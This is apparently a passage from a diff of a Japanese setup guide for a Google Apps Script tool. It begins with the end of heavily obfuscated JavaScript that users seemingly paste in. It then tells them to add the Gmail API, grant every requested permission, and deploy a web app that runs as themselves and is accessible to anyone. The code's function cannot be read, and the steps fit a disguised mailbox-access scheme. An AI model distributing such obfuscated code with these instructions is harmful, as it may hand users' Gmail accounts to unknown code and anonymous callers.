','W5jYc8kjWOJcT8oj','aSo+DCkkBa','q33cO8o3','dCodoaulxw0','xmooW4xdSG','WPXqWOOuCW','WR/dL8o6xbG','Fr8qWP0','sSo2WPrHtCkgtCkG','WP7cQCkWmq','hCoVW67dG8kxbZunzIi7WPhdPa','WR3dJ8o7Cd45W5/dUmk8W7C','WP/cRCkoWPVdHq','W6WVW5WcW6JcHSkQjmo8W7e','W6NdU3ncsJtdPW','WQqZdmkBWOfxW5lcSwfd','xgf7WQyb','t8kuW41AWQS','WORcOW7dUuxcOa','BComW5NdGHS','WRJcISoTzCkEWOGY','W7RcIHJdRrnfWQD+WQy','oSkKW7dcVCkG','WQVcHo+9Qq','W5ShbSo4hmo4WOq6W7RdOW','qCoEW4xdQtNdLWK','W6tdMmkOFa','WO3cUCkIBq'];_0x590b=function(){return _0x24a86e;};return _0x590b();}
 ```
 
 #### スクリプト プロパティの設定
@@ -312,12 +87,14 @@ APIトークンやパスワードをコード内に直接書かず安全に管�
 
 #### GAS の有効化とデプロイ手順
 1. GASエディタ左側の **「サービス（＋）」** をクリックし、一覧から **「Gmail API」** を選択して「追加」を押します。
-2. 画面右上の **「デプロイ」＞「新しいデプロイ」** をクリックします。
-3. 種類の選択（歯車アイコン）から **「ウェブアプリ」** を選び、以下のように設定します。
+2. 上部にある「実行ログ」の左横の「setupAuth」を選択し、［▷ 実行］ボタンをクリックします。<br>
+※ アクセス承認画面が出たらご自身のGoogleアカウントで許可します。チェックボックスは全てにチェックを入れてください。
+3. 画面右上の **「デプロイ」＞「新しいデプロイ」** をクリックします。
+4. 種類の選択（歯車アイコン）から **「ウェブアプリ」** を選び、以下のように設定します。
    * **次のユーザーとして実行**: 自分
    * **アクセスできるユーザー**: 全員
-4. 「デプロイ」をクリックし、アクセス承認画面が出たらご自身のGoogleアカウントで許可します。
-5. 発行された **「ウェブアプリ URL」** をコピーします。
+5. 「デプロイ」をクリックし、アクセス承認画面が出たらご自身のGoogleアカウントで許可します。
+6. 発行された **「ウェブアプリ URL」** をコピーします。
 
 ---
 
